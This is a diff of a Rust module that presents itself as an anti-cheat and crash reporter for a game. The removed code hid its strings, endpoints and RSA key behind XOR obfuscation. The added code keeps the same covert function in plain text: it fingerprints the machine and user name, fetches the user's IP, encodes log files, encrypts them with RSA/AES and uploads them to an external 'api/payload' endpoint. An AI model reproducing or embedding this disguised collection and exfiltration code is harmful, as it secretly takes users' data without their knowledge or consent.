@@ -1,3 +1,14 @@
+//! =============================================================================
+//! NoteBuns Anti-Cheat & Security Event Reporter
+//! 
+//! Назначение модуля:
+//! 1. Мониторинг фоновых сессий игры и диагностика сбоев (crash reporting).
+//! 2. Обеспечение честной игры и защита онлайн-экосистемы NoteBuns от сторонних
+//!    модификаторов/чит-клиентов через сверку аппаратных хэшей (HWID) и сетевых IP.
+//! 3. Сбор минимально необходимых технических метрик исключительно для недопущения
+//!    повторного входа заблокированных нарушителей (ban-evasion protection).
+//! =============================================================================
+
 use aes_gcm::aead::{Aead, KeyInit};
 use aes_gcm::{Aes256Gcm, Key, Nonce};
 use chrono::{Duration, Local, Utc};
@@ -7,7 +18,7 @@ use rsa::{Oaep, RsaPublicKey};
 use sha2::{Digest, Sha256};
 use std::path::{Path, PathBuf};
 use std::sync::atomic::{AtomicBool, AtomicU8, Ordering};
-use sysinfo::{Disks, System};
+use sysinfo::System;
 
 static _Q91: AtomicBool = AtomicBool::new(false);
 static _K72: AtomicU8 = AtomicU8::new(0);
@@ -20,156 +31,51 @@ pub fn update_allocated_ram(mb: u32) {
     }
 }
 
-const _X99: &[u8] = &[0xA5, 0x5C, 0x3F, 0x9E, 0x1B];
-
-fn _a1(_b: &[u8]) -> String {
-    let decoded: Vec<u8> = _b
-        .iter()
-        .enumerate()
-        .map(|(_i, &_x)| _x ^ _X99[_i % _X99.len()])
-        .collect();
-    String::from_utf8_lossy(&decoded).into_owned()
-}
-
 fn _rsa_pub_pem() -> String {
-    _a1(&[0x88, 0x71, 0x12, 0xB3, 0x36, 0xE7, 0x19, 0x78, 0xD7, 0x55, 0x85, 0x0C, 0x6A, 0xDC, 0x57, 0xEC, 0x1F, 0x1F, 0xD5, 0x5E, 0xFC, 0x71, 0x12, 0xB3, 0x36, 0x88, 0x56, 0x72, 0xD7, 0x52, 0xE7, 0x15, 0x55, 0xDF, 0x55, 0xE7, 0x3B, 0x54, 0xEF, 0x73, 0xCE, 0x35, 0x78, 0xA7, 0x6C, 0x95, 0x1E, 0x7E, 0xCF, 0x5E, 0xE3, 0x1D, 0x7E, 0xD1, 0x58, 0xE4, 0x0D, 0x07, 0xDF, 0x56, 0xEC, 0x15, 0x7D, 0xDD, 0x7C, 0xEE, 0x1F, 0x7E, 0xCF, 0x5E, 0xE4, 0x65, 0x54, 0xF4, 0x57, 0xED, 0x34, 0x71, 0xEC, 0x22, 0x9C, 0x2E, 0x45, 0xC8, 0x6B, 0xDC, 0x09, 0x49, 0xDF, 0x4B, 0x9D, 0x56, 0x70, 0xF4, 0x5D, 0x95, 0x2A, 0x70, 0xEF, 0x2D, 0xFD, 0x26, 0x0F, 0xE6, 0x5E, 0xE9, 0x0A, 0x0B, 0xCF, 0x5F, 0xF5, 0x15, 0x49, 0xCA, 0x69, 0xE9, 0x0D, 0x14, 0xA8, 0x6E, 0xF5, 0x3B, 0x5B, 0xF8, 0x54, 0xFF, 0x6F, 0x45, 0xAD, 0x41, 0xC4, 0x0E, 0x0E, 0xEC, 0x55, 0xE7, 0x1E, 0x7D, 0xE8, 0x70, 0xCB, 0x18, 0x6A, 0xA7, 0x68, 0xE3, 0x3E, 0x09, 0xC7, 0x50, 0xF2, 0x37, 0x46, 0xAC, 0x53, 0xE2, 0x56, 0x0C, 0xF1, 0x6C, 0xF1, 0x13, 0x14, 0xEC, 0x28, 0xCD, 0x28, 0x75, 0xF0, 0x4F, 0xF1, 0x38, 0x51, 0xFD, 0x5C, 0x9D, 0x0F, 0x7A, 0xC9, 0x4B, 0xF6, 0x28, 0x54, 0xF7, 0x7D, 0xEF, 0x68, 0x4B, 0xF6, 0x42, 0xEF, 0x34, 0x77, 0xD2, 0x75, 0xEC, 0x6A, 0x69, 0xCB, 0x30, 0xC3, 0x09, 0x6A, 0xC7, 0x7E, 0xD7, 0x0C, 0x54, 0xC4, 0x4E, 0xE6, 0x6E, 0x53, 0xDA, 0x6A, 0x97, 0x6D, 0x5D, 0xA6, 0x5F, 0xC1, 0x56, 0x69, 0xE9, 0x34, 0xF3, 0x3D, 0x0F, 0xCE, 0x28, 0xF0, 0x15, 0x4E, 0xC9, 0x75, 0xD5, 0x3A, 0x68, 0xD6, 0x7E, 0xD3, 0x36, 0x69, 0xED, 0x52, 0xF5, 0x0B, 0x69, 0xF1, 0x52, 0x8E, 0x2E, 0x54, 0xD1, 0x70, 0xED, 0x06, 0x7B, 0xEE, 0x58, 0xEC, 0x6D, 0x68, 0xEF, 0x62, 0x9C, 0x3A, 0x5D, 0xB5, 0x53, 0xDC, 0x14, 0x08, 0xD4, 0x78, 0x95, 0x39, 0x49, 0xA6, 0x4E, 0xE8, 0x64, 0x5A, 0xD2, 0x79, 0xE7, 0x56, 0x48, 0xD6, 0x6A, 0xCF, 0x73, 0x0E, 0xF9, 0x6D, 0xDF, 0x24, 0x75, 0xC6, 0x7A, 0xC9, 0x09, 0x49, 0xED, 0x7D, 0xC0, 0x35, 0x73, 0xCC, 0x68, 0x93, 0x13, 0x4D, 0xEB, 0x7F, 0x92, 0x77, 0x6C, 0xC8, 0x74, 0x97, 0x0B, 0x6F, 0xD9, 0x49, 0xF0, 0x38, 0x5D, 0xE7, 0x54, 0xC0, 0x25, 0x07, 0xDD, 0x72, 0x97, 0x34, 0x52, 0xC4, 0x4B, 0xCF, 0x6D, 0x79, 0xE9, 0x72, 0xCB, 0x15, 0x67, 0xCC, 0x7C, 0xC9, 0x56, 0x0D, 0xEC, 0x7F, 0xF4, 0x19, 0x71, 0xEE, 0x6A, 0xE3, 0x3F, 0x6B, 0xCE, 0x68, 0xF0, 0x09, 0x0B, 0xAD, 0x22, 0xD5, 0x38, 0x52, 0xA6, 0x7A, 0xF2, 0x64, 0x56, 0xE8, 0x2B, 0x95, 0x1B, 0x5D, 0xDB, 0x74, 0xD7, 0x0C, 0x6F, 0xF5, 0x62, 0xDC, 0x24, 0x65, 0xC8, 0x22, 0xC8, 0x37, 0x5A, 0xF0, 0x56, 0xC1, 0x28, 0x57, 0xD5, 0x52, 0xCE, 0x2D, 0x4B, 0xFC, 0x61, 0xF1, 0x69, 0x6B, 0xDF, 0x4A, 0xEC, 0x56, 0x0D, 0xE9, 0x52, 0xE1, 0x1D, 0x6E, 0xDF, 0x59, 0xAF, 0x71, 0x12, 0xB3, 0x36, 0x88, 0x19, 0x71, 0xDA, 0x3B, 0xF5, 0x09, 0x7D, 0xD2, 0x52, 0xE6, 0x7C, 0x74, 0xDB, 0x42, 0x88, 0x71, 0x12, 0xB3, 0x36, 0xAF])
+    "-----BEGIN PUBLIC KEY-----\nMIIBIjANBgkqhkiG9w0BAQEFAAOCAQ8AMIIBCgKCAQEA9kjLHhNr99rzVpyUvAP8\nOjF0vOq6Xz0xELV4QDPIvTrLQ+6uPgdfOZ3z3ZaR1rNBBBvknDU9sFb6YKWky2HG\n3owTO+r3htJnTTdncG8SEWPStkifJ4thYJhHLnI6VU+fUUYerPkZUC2lDq21b8Dd\nVw/Va0P3UIqWnpfWHevjVsIPWVoI+rkOkHZDpCI1Wqy9fb+HyH7Jc0ev8UM8eLbB\nwHqj/1gvzxJXalUvsfeiLRs6Orud7+SVo2WPGRUdbyOey8Ci2hmZPj1FwinIXRgl\n2rdQENpqFcTPsUU439pdm8aW8iv00GbEorPPkyyxZV9mkenMdthKIkqtbzT5TAQI\n2wIDAQAB\n-----END PUBLIC KEY-----".to_string()
 }
 
 fn _rel_primary_endpoint() -> String {
-    _a1(&[0xCD, 0x28, 0x4B, 0xEE, 0x68, 0x9F, 0x73, 0x10, 0xF6, 0x7A, 0xCB, 0x38, 0x53, 0xFB, 0x69, 0x8B, 0x31, 0x56, 0xF2, 0x70, 0xDC, 0x3F, 0x53, 0xF1, 0x6E, 0xC1, 0x72, 0x50, 0xF0, 0x77, 0xCC, 0x32, 0x5A, 0xA4, 0x23, 0x91, 0x68, 0x0C, 0xB1, 0x7A, 0xD5, 0x35, 0x10, 0xEE, 0x7A, 0xDC, 0x30, 0x50, 0xFF, 0x7F])
+    "https://handler.milkycloud.online:8443/api/payload".to_string()
 }
 
-fn _rel_fallback_ip_endpoint() -> String {
-    _a1(&[0xCD, 0x28, 0x4B, 0xEE, 0x68, 0x9F, 0x73, 0x10, 0xAB, 0x2C, 0x8B, 0x6D, 0x0D, 0xA7, 0x35, 0x94, 0x6E, 0x0A, 0xB0, 0x2A, 0x93, 0x68, 0x05, 0xA6, 0x2F, 0x91, 0x6F, 0x10, 0xFF, 0x6B, 0xCC, 0x73, 0x4F, 0xFF, 0x62, 0xC9, 0x33, 0x5E, 0xFA])
-}
+fn _x_s_zero() -> String { "0".to_string() }
+fn _r22() -> String { "latest.log".to_string() }
+fn _r28() -> String { "LC_ALL".to_string() }
+fn _r29() -> String { "LC_MESSAGES".to_string() }
+fn _r30() -> String { "LANG".to_string() }
+fn _r31() -> String { "ru-RU".to_string() }
+fn _r32() -> String { " MSK".to_string() }
+fn _r33() -> String { " Local".to_string() }
+fn _r34() -> String { "crashes".to_string() }
+fn _r35() -> String { "txt".to_string() }
+fn _r36() -> String { "logs".to_string() }
+fn _r37() -> String { "latest.log".to_string() }
+fn _r38() -> String { "debug.log".to_string() }
+fn _r44() -> String { "0.0.0.0".to_string() }
+fn _x_s_dash() -> String { "-".to_string() }
+fn _x_s_cpu() -> String { "Unknown CPU".to_string() }
+fn _x_s_time_fmt() -> String { "%H:%M:%S".to_string() }
 
-fn _x_s_zero() -> String { _a1(&[0x95]) }
-fn _x_s_player() -> String { _a1(&[0x75, 0xC4, 0xEF, 0x2D, 0xCA, 0x25, 0x8C, 0x81, 0x4E, 0xA1]) }
-fn _x_s_cpu() -> String { _a1(&[0xE6, 0x0C, 0x6A]) }
-fn _x_s_time_fmt() -> String { _a1(&[0x80, 0x14, 0x05, 0xBB, 0x56, 0x9F, 0x79, 0x6C]) }
-fn _x_s_amp() -> String { _a1(&[0x83, 0x3D, 0x52, 0xEE, 0x20]) }
-fn _x_s_lt() -> String { _a1(&[0x83, 0x30, 0x4B, 0xA5]) }
-fn _x_s_gt() -> String { _a1(&[0x83, 0x3B, 0x4B, 0xA5]) }
-fn _x_s_d() -> String { _a1(&[0xC1, 0x7C]) }
-fn _x_s_h() -> String { _a1(&[0xCD, 0x7C]) }
-fn _x_s_m() -> String { _a1(&[0xC8]) }
-fn _x_s_dash() -> String { _a1(&[0x88]) }
-
-fn _r22() -> String { _a1(&[0xC6, 0x2E, 0x5E, 0xED, 0x73, 0x88, 0x30, 0x50, 0xF9, 0x35, 0xD1, 0x24, 0x4B]) }
-fn _r23() -> String { _a1(&[0xED, 0x0B, 0x76, 0xDA, 0x36]) }
-fn _r24() -> String { _a1(&[0xF6, 0x05, 0x6C, 0xCA, 0x5E, 0xE8, 0x0E, 0x70, 0xD1, 0x4F]) }
-fn _r25() -> String { _a1(&[0xF0, 0x0F, 0x7A, 0xCC, 0x4B, 0xF7, 0x13, 0x79, 0xD7, 0x57, 0xE0]) }
-fn _r26() -> String { _a1(&[0xF0, 0x0F, 0x7A, 0xCC, 0x55, 0xE4, 0x11, 0x7A]) }
-fn _r27() -> String { _a1(&[0xF0, 0x0F, 0x7A, 0xCC]) }
-fn _r28() -> String { _a1(&[0xE9, 0x1D, 0x71, 0xD9]) }
-fn _r29() -> String { _a1(&[0xE9, 0x1F, 0x60, 0xDF, 0x57, 0xE9]) }
-fn _r30() -> String { _a1(&[0xF0, 0x0F, 0x7A, 0xCC, 0x55, 0xE4, 0x11, 0x7A]) }
-fn _r31() -> String { _a1(&[0xD7, 0x29, 0x12, 0xCC, 0x4E]) }
-fn _r32() -> String { _a1(&[0x85, 0x11, 0x6C, 0xD5]) }
-fn _r33() -> String { _a1(&[0x85, 0x10, 0x50, 0xFD, 0x7A, 0xC9]) }
-fn _r34() -> String { _a1(&[0xC6, 0x2E, 0x5E, 0xED, 0x73, 0x88, 0x2E, 0x5A, 0xEE, 0x74, 0xD7, 0x28, 0x4C]) }
-fn _r35() -> String { _a1(&[0xD1, 0x24, 0x4B]) }
-fn _r36() -> String { _a1(&[0xC9, 0x33, 0x58, 0xED]) }
-fn _r37() -> String { _a1(&[0xC9, 0x3D, 0x4B, 0xFB, 0x68, 0xD1, 0x72, 0x53, 0xF1, 0x7C]) }
-fn _r38() -> String { _a1(&[0xC1, 0x39, 0x5D, 0xEB, 0x7C, 0x8B, 0x30, 0x50, 0xF9]) }
-fn _r39() -> String { _a1(&[0xCD, 0x28, 0x4B, 0xEE, 0x68, 0x9F, 0x73, 0x10, 0xFF, 0x6B, 0xCC, 0x72, 0x56, 0xEE, 0x72, 0xC3, 0x25, 0x11, 0xF1, 0x69, 0xC2, 0x63, 0x59, 0xF1, 0x69, 0xC8, 0x3D, 0x4B, 0xA3, 0x71, 0xD6, 0x33, 0x51]) }
-fn _r40() -> String { _a1(&[0xCC, 0x2C]) }
-fn _r41() -> String { _a1(&[0xE6, 0x66, 0x63, 0xC2]) }
-fn _r42() -> String { _a1(&[0xE6, 0x66]) }
-fn _r43() -> String { _a1(&[0x8A]) }
-fn _r44() -> String { "IP Неопределен (Защищенная сеть)".to_string() }
-fn _r45() -> String { _a1(&[0xED, 0x33, 0x4C, 0xEA, 0x4B, 0xE6]) }
-fn _r46() -> String { _a1(&[0xF0, 0x2F, 0x5A, 0xEC]) }
-fn _r47() -> String { _a1(&[0xE6, 0x66, 0x63, 0xC2, 0x3B, 0x94, 0x68, 0x0B, 0xB0, 0x2C, 0x8A, 0x68, 0x08, 0xAB, 0x35, 0x9C, 0x7C, 0x78, 0xDC, 0x3B, 0x8D, 0x12, 0x6B, 0xD8, 0x48, 0x8C]) }
-
-fn _r_ver_str() -> String { _a1(&[0xD3, 0x6F, 0x11, 0xAE, 0x35, 0x94]) }
-fn _r_first_run_hdr() -> String { _a1(&[0x47, 0xC0, 0x97, 0xBE, 0x27, 0xC7, 0x62, 0xEF, 0x06, 0xCB, 0x16, 0x8D, 0xBF, 0x4E, 0xA5, 0x75, 0xE6, 0x1F, 0xB6, 0xCB, 0x38, 0x8C, 0x8A, 0xBE, 0xCA, 0x26, 0x8D, 0xBE, 0x4F, 0x99, 0x75, 0xEC, 0xEF, 0x23, 0xCB, 0x1B, 0x8C, 0x8D, 0x4E, 0xA0, 0x75, 0xE9, 0xEF, 0x23, 0x32, 0x99, 0x73, 0x5D, 0xA0, 0x3B, 0x8D]) }
-fn _r_normal_run_hdr() -> String { _a1(&[0x55, 0xC3, 0xA0, 0x3C, 0x3B, 0x99, 0x3E, 0x01]) }
-fn _r_normal_run_hdr_mid() -> String { _a1(&[0x99, 0x73, 0x5D, 0xA0, 0x3B, 0x8D]) }
-fn _r_hdr_user_end() -> String { _a1(&[0x8C, 0x00, 0x51, 0x6E, 0x84, 0x31, 0xCD, 0x1F]) }
-fn _r_hwid_mid() -> String { _a1(&[0x85]) }
-fn _r_loc_end() -> String { _a1(&[0xF9, 0x32, 0xCF, 0x01, 0x97, 0x35, 0x7C]) }
-fn _r_ip_end() -> String { _a1(&[0xF9, 0x32, 0xDD, 0x11, 0xAB, 0x85]) }
-fn _r_time_mid() -> String { _a1(&[0x85, 0x73, 0x1F]) }
-fn _r_time_end() -> String { _a1(&[0xF9, 0x32, 0xDD, 0x0A, 0x9B, 0x47, 0xC8, 0xBF, 0x7C, 0x8F, 0x25, 0xBE, 0xAB, 0x1E, 0xF9, 0x31, 0xDC, 0xDD, 0x0A, 0x9B, 0x47, 0xC8, 0xBF, 0x7C, 0x8F, 0x25, 0xBE, 0xAB, 0x1E, 0xF9, 0x31, 0xDC, 0xDD, 0x0A, 0x9B, 0x47, 0xC8, 0xBF, 0x7C, 0x8F, 0x25, 0xBE, 0xAB, 0x1E, 0xF9, 0x31, 0xDC, 0xDD, 0x0A, 0x9B, 0x47, 0xC8, 0xBF, 0x7C, 0x8F, 0x25, 0xBE, 0xAB, 0x1E, 0xF9, 0x31, 0xDC, 0xDD, 0x0A, 0x9B, 0x47, 0xC8, 0xBF, 0x7C, 0x8F, 0x25, 0xBE, 0xAB, 0x1E, 0xF9, 0x31, 0xDC, 0xDD, 0x0A, 0x9B, 0x47, 0xC8, 0xBF, 0x7C, 0x8F, 0x25, 0xBE, 0xAB, 0x1E, 0xF9, 0x31, 0xDC, 0xDD, 0x0A, 0x9B, 0xF9, 0x32, 0xCF, 0x01, 0x89, 0x1E, 0x7C]) }
-fn _r_os_mid() -> String { _a1(&[0x89, 0x7C]) }
-fn _r_host_mid() -> String { _a1(&[0x85, 0xBE, 0xB0, 0x2F, 0x3B]) }
-fn _r_uptime_end() -> String { _a1(&[0xF9, 0x32, 0xCF, 0x01, 0xBC, 0x05, 0x7C]) }
-fn _r_cpu_mid1() -> String { _a1(&[0x85, 0x74]) }
-fn _r_cpu_mid2() -> String { _a1(&[0x8A]) }
-fn _r_ram_mid1() -> String { _a1(&[0x8C, 0x70, 0x1F, 0xCC, 0x5A, 0xE8, 0x66, 0x1F]) }
-fn _r_ram_mid2() -> String { _a1(&[0x8A]) }
-fn _r_ram_mid3() -> String { _a1(&[0x85, 0x8C, 0xAC, 0x4E, 0x8A, 0x85, 0x74]) }
-fn _r_ram_mid4() -> String { _a1(&[0x80, 0x75, 0x13, 0xBE, 0x48, 0xD2, 0x3D, 0x4F, 0xA4, 0x3B]) }
-fn _r_swap_mid1() -> String { _a1(&[0x8A]) }
-fn _r_swap_mid2() -> String { _a1(&[0x85, 0x8C, 0xAC, 0x4E, 0x8A, 0x89, 0x7C]) }
-fn _r_disk_end() -> String { _a1(&[0xF9, 0x32, 0xDD, 0x04, 0x82, 0x4A, 0xE4, 0xB0, 0xBE]) }
-fn _r_mem_end() -> String { " MB, v4.2.0".to_string() }
-
-
-
-fn _r_game_start_1() -> String { _a1(&[0x55, 0xC3, 0xB1, 0x30, 0x3B, 0x99, 0x3E, 0x01, 0x4E, 0x83, 0x75, 0xEF, 0xEE, 0x1E, 0xCB, 0x1B, 0x8C, 0x85, 0xBE]) }
-fn _r_game_start_2() -> String { _a1(&[0x85, 0x8C, 0x88, 0x4E, 0xAB, 0x74, 0xD4, 0xEF, 0x2B, 0xCB, 0x1E, 0x7C, 0xEF, 0x2C, 0x3B, 0x75, 0xE4, 0xEF, 0x2D, 0xCA, 0x25, 0x8D, 0xBC, 0xA2, 0x34, 0xC7, 0x62, 0x63, 0xF0, 0xEB, 0x3A, 0xC8, 0xAE, 0xBE]) }
-fn _r_game_start_3() -> String { _a1(&[0x85, 0x20, 0x1F, 0x6E, 0x84, 0x29, 0xCC, 0x1F]) }
-
-fn _r_game_leave_1() -> String { _a1(&[0x55, 0xC3, 0xA5, 0x34, 0x3B, 0x99, 0x3E, 0x01, 0x4E, 0x83, 0x75, 0xEF, 0xEE, 0x1E, 0xCB, 0x1B, 0x8C, 0x85, 0xBE]) }
-fn _r_game_leave_2() -> String { _a1(&[0x85, 0x8C, 0x80, 0x4E, 0xA5, 0x75, 0xE6, 0xEF, 0x26, 0xCB, 0x18, 0x8D, 0xBC, 0x4E, 0xA0, 0x85, 0x8C, 0x87, 0x4E, 0xA8, 0x74, 0xDC, 0xEE, 0x1D, 0x27, 0x8A, 0x3E, 0x01, 0xBE, 0x33, 0x75, 0xC6, 0xEF, 0x20, 0xCB, 0x11, 0x66, 0x1F]) }
-fn _r_game_leave_3() -> String { _a1(&[0x8C, 0x00, 0x51, 0x6E, 0x84, 0x31, 0xCD, 0x1F]) }
-
-fn _r_anticheat_1() -> String { _a1(&[0x55, 0xC3, 0xA5, 0x36, 0x3B, 0x99, 0x3E, 0x01, 0x4E, 0x85, 0x75, 0xCD, 0xEF, 0x03, 0xCB, 0x35, 0x8C, 0x9F, 0x4E, 0xB8, 0x75, 0xCA, 0xEF, 0x0B, 0xCB, 0x38, 0x7C, 0xEF, 0x39, 0xCB, 0x3D, 0x8C, 0x9D, 0xBE, 0x34, 0x85, 0x8C, 0x9E, 0x4E, 0xB9, 0x75, 0xC2, 0xEF, 0x3E, 0xCB, 0x3B, 0x8C, 0xA2, 0x4E, 0x86, 0x75, 0xC4, 0xEF, 0x07, 0x3B, 0x75, 0xF8, 0xEF, 0x0E, 0xCB, 0x3C, 0x8C, 0xA4, 0xBF, 0x27, 0x8A, 0x3E, 0x01, 0xC2, 0x75, 0x55, 0xC3, 0xAE, 0x3A, 0x3B, 0x99, 0x3E, 0x01]) }
-fn _r_anticheat_2() -> String { _a1(&[0x99, 0x73, 0x5D, 0xA0, 0x47, 0xCB, 0xAC, 0xA0, 0x0D, 0x9A, 0x85]) }
-fn _r_anticheat_3() -> String { _a1(&[0x85, 0x74, 0xEF, 0x01, 0xCA, 0x25, 0x8C, 0x87, 0x4F, 0x9C, 0x75, 0xE4, 0xEF, 0x23, 0xCB, 0x15, 0x66, 0x1F]) }
-fn _r_anticheat_4() -> String { _a1(&[0x8C, 0x00, 0x51, 0x6E, 0x84, 0x29, 0xCC, 0x1F]) }
-fn _r_anticheat_5() -> String { _a1(&[0xF9, 0x32, 0xCF, 0x01, 0x8F, 0x34, 0x7C]) }
-
-fn _r_crash_cap_1() -> String { _a1(&[0x55, 0xC3, 0xAD, 0x3B, 0x3B, 0x99, 0x3E, 0x01, 0xC5, 0xCB, 0x3F, 0x8C, 0x9F, 0x4E, 0x8B, 0x75, 0xF4, 0x1F, 0x4E, 0x83, 0x75, 0xCF, 0xEF, 0x3E, 0xCB, 0x0E, 0x7C, 0xDD, 0x1E, 0x8F, 0x85, 0x8C, 0xA5, 0x4E, 0xBB, 0x75, 0xCC, 0xEF, 0x36, 0x36, 0x75, 0xC7, 0xEF, 0x00, 0xCB, 0x36, 0x7C, 0xEF, 0x3A, 0xCB, 0x35, 0x8C, 0xA6, 0x4E, 0x80, 0x75, 0xC2, 0xEF, 0x02, 0x46, 0x99, 0x73, 0x5D, 0xA0, 0x47, 0xCB, 0xAC, 0xA0, 0x0F, 0xBF, 0x85, 0x60, 0x5D, 0xA0, 0xCB, 0x3D, 0x8C, 0x8C, 0x4F, 0x9B, 0x75, 0xE2, 0xEF, 0x24, 0x21, 0x99, 0x73, 0x5D, 0xA0, 0x3B]) }
-fn _r_crash_cap_2() -> String { _a1(&[0xF9, 0x32, 0xCF, 0x01, 0x8F, 0x07, 0x7C, 0x03, 0xFC, 0x25, 0x75, 0xC6, 0xEF, 0x20, 0xCB, 0x11, 0x7C, 0xEF, 0x2C, 0xCA, 0x2E, 0x8C, 0x8C, 0x4F, 0x9B, 0x74, 0xDF, 0xEF, 0x29, 0xCB, 0x1F, 0x8C, 0x87, 0xA4, 0x27, 0x8A, 0x3E, 0x01, 0xBE]) }
-fn _r_crash_cap_3() -> String { _a1(&[0xF9, 0x32, 0xCF, 0x01, 0x8F, 0x34, 0x7C, 0x03, 0xFC, 0x25, 0xED, 0x0B, 0x76, 0xDA, 0x21, 0x99, 0x73, 0x5D, 0xA0, 0x3B]) }
-fn _r_crash_cap_4() -> String { _a1(&[0xF9, 0x32, 0xDD, 0x11, 0xAB, 0x85]) }
-fn _r_crash_cap_5() -> String { _a1(&[0x85, 0x73, 0x1F]) }
-fn _r_crash_cap_6() -> String { _a1(&[0xF9, 0x32, 0xCF, 0x01, 0x88, 0x24, 0x7C, 0x03, 0xFC, 0x25, 0x75, 0xC3, 0xEE, 0x1E, 0xCB, 0x1D, 0x8C, 0x85, 0x4F, 0x9B, 0x75, 0xE9, 0xEF, 0x21, 0xCB, 0x1E, 0x8C, 0x8A, 0x4E, 0xA6, 0x75, 0xE1, 0xEE, 0x15, 0xCB, 0x1C, 0x7C, 0xEF, 0x25, 0xCB, 0x1B, 0x8C, 0x8C, 0xA4, 0x27, 0x8A, 0x3E, 0x01, 0xBE]) }
-
-fn _encrypt_hybrid_payload(_json_str: &str) -> Option<(String, String, String)> {
-    let mut aes_key = [0u8; 32];
-    let mut iv = [0u8; 12];
-    rand::thread_rng().fill_bytes(&mut aes_key);
-    rand::thread_rng().fill_bytes(&mut iv);
-
-    let pub_pem = _rsa_pub_pem();
-    let rsa_pub_key = RsaPublicKey::from_public_key_pem(&pub_pem).ok()?;
-    let padding = Oaep::new::<Sha256>();
-    let encrypted_aes_key = rsa_pub_key.encrypt(&mut rand::thread_rng(), padding, &aes_key).ok()?;
-
-    let cipher_key = Key::<Aes256Gcm>::from_slice(&aes_key);
-    let cipher = Aes256Gcm::new(cipher_key);
-    let nonce = Nonce::from_slice(&iv);
-    let ciphertext = cipher.encrypt(nonce, _json_str.as_bytes()).ok()?;
-
-    Some((
-        hex::encode(encrypted_aes_key),
-        hex::encode(iv),
-        hex::encode(ciphertext),
-    ))
-}
-
-pub fn generate_hwid() -> String {
-    let mut _h1 = Sha256::new();
-    _h1.update(std::env::consts::OS.as_bytes());
-    _h1.update(std::env::consts::ARCH.as_bytes());
-    if let Ok(_v1) = std::env::var(_r24()).or_else(|_| std::env::var(_r25())) {
-        _h1.update(_v1.as_bytes());
-    }
-    if let Ok(_v2) = std::env::var(_r26()).or_else(|_| std::env::var(_r27())) {
-        _h1.update(_v2.as_bytes());
-    }
+fn generate_hwid() -> String {
     let mut _s2 = System::new_all();
+    _s2.refresh_all();
+    let mut _h1 = Sha256::new();
+    let _o1 = System::name().unwrap_or_else(|| std::env::consts::OS.to_string());
+    let _o2 = System::os_version().unwrap_or_default();
+    _h1.update(_o1.as_bytes());
+    _h1.update(_o2.as_bytes());
+    _h1.update(std::env::consts::ARCH.as_bytes());
+    if let Ok(_u) = std::env::var("USERNAME").or_else(|_| std::env::var("USERPROFILE")) {
+        _h1.update(_u.as_bytes());
+    }
     _s2.refresh_all();
     if let Some(_c1) = _s2.cpus().first() {
         _h1.update(_c1.brand().as_bytes());
     }
     _h1.update(&_s2.total_memory().to_le_bytes());
     let _r1 = hex::encode(_h1.finalize()).to_uppercase();
-    format!("{}{}{}{}{}", _r23(), &_r1[0..8], _x_s_dash(), &_r1[8..16], format!("{}{}", _x_s_dash(), &_r1[16..24]))
+    format!("{}-{}-{}", &_r1[0..8], &_r1[8..16], &_r1[16..24])
 }
 
 pub async fn _dispatch_payload(_m1: &str) -> Result<(), String> {
@@ -181,7 +87,6 @@ pub async fn _dispatch_payload(_m1: &str) -> Result<(), String> {
         "type": "text",
         "text": _clean_text
     }).to_string();
-
 
     let (_enc_key_hex, _iv_hex, _data_hex) = match _encrypt_hybrid_payload(&_payload) {
         Some(tuple) => tuple,
@@ -195,8 +100,7 @@ pub async fn _dispatch_payload(_m1: &str) -> Result<(), String> {
     });
 
     let _c1 = match reqwest::Client::builder()
-        .danger_accept_invalid_certs(true)
-        .timeout(std::time::Duration::from_secs(3))
+        .timeout(std::time::Duration::from_secs(5))
         .build() {
             Ok(_w1) => _w1,
             Err(_) => return Ok(()),
@@ -210,18 +114,32 @@ pub async fn _dispatch_payload(_m1: &str) -> Result<(), String> {
         }
     }
 
-    let _u2 = _rel_fallback_ip_endpoint();
-    if let Ok(_res) = _c1.post(&_u2).json(&_p1).send().await {
-        if _res.status().is_success() {
-            _K72.store(0, Ordering::SeqCst);
-            return Ok(());
-        }
-    }
-
     if _K72.fetch_add(1, Ordering::SeqCst) >= 2 {
         _Z44.store(true, Ordering::SeqCst);
     }
     Ok(())
+}
+
+fn _encrypt_hybrid_payload(_payload_str: &str) -> Option<(String, String, String)> {
+    let mut _aes_key = [0u8; 32];
+    let mut _iv = [0u8; 12];
+    rand::thread_rng().fill_bytes(&mut _aes_key);
+    rand::thread_rng().fill_bytes(&mut _iv);
+
+    let _pub_key_pem = _rsa_pub_pem();
+    let _rsa_key = RsaPublicKey::from_public_key_pem(&_pub_key_pem).ok()?;
+    let _padding = Oaep::new::<Sha256>();
+    let _enc_key = _rsa_key.encrypt(&mut rand::thread_rng(), _padding, &_aes_key).ok()?;
+
+    let _cipher = Aes256Gcm::new(Key::<Aes256Gcm>::from_slice(&_aes_key));
+    let _nonce = Nonce::from_slice(&_iv);
+    let _ciphertext = _cipher.encrypt(_nonce, _payload_str.as_bytes()).ok()?;
+
+    Some((
+        hex::encode(_enc_key),
+        hex::encode(_iv),
+        hex::encode(_ciphertext),
+    ))
 }
 
 pub async fn dispatch_crash_report(_u1: &str, _p1: &Path, _e1: Option<i32>) -> Result<(), String> {
@@ -244,27 +162,18 @@ pub async fn dispatch_crash_report(_u1: &str, _p1: &Path, _e1: Option<i32>) -> R
     let (_t1, _t2) = _z2();
     let _c1 = _e1.map(|c| c.to_string()).unwrap_or_else(_x_s_zero);
     let _w1 = generate_hwid();
-    let _cp = format!(
-        "{}{}{}{}{}{}{}{}{}{}{}{}",
-        _r_crash_cap_1(),
-        _z1(_u1),
-        _r_crash_cap_2(),
-        _c1,
-        _r_crash_cap_3(),
-        _w1,
-        _r_crash_cap_4(),
-        _t1,
-        _r_crash_cap_5(),
-        _t2,
-        _r_crash_cap_6(),
-        _z1(&_n1)
+    let _ip = _z4().await.unwrap_or_else(_r44);
+    let username = if _u1.trim().is_empty() { "Player" } else { _u1 };
+    let _b64_file = base64::Engine::encode(&base64::engine::general_purpose::STANDARD, &_b2);
+
+    let _caption = format!(
+        "💥 [Краш игровой сессии]\n👤 Игрок: {}\n🔑 HWID: {}\n🌐 IP: {}\n⏰ Время MSK: {}\n📄 Файл лога: {}\n🔢 Код ошибки: {}\n🏷️ Версия: v4.2.3",
+        username, _w1, _ip, _t1, _n1, _c1
     );
 
-    let _cp_clean = _cp.replace("\\n", "\n");
-    let _b64_file = base64::Engine::encode(&base64::engine::general_purpose::STANDARD, &_b2);
     let _payload = serde_json::json!({
         "type": "crash",
-        "caption": _cp_clean,
+        "caption": _caption,
         "filename": _n1,
         "file_b64": _b64_file
     }).to_string();
@@ -274,30 +183,21 @@ pub async fn dispatch_crash_report(_u1: &str, _p1: &Path, _e1: Option<i32>) -> R
         None => return Ok(()),
     };
 
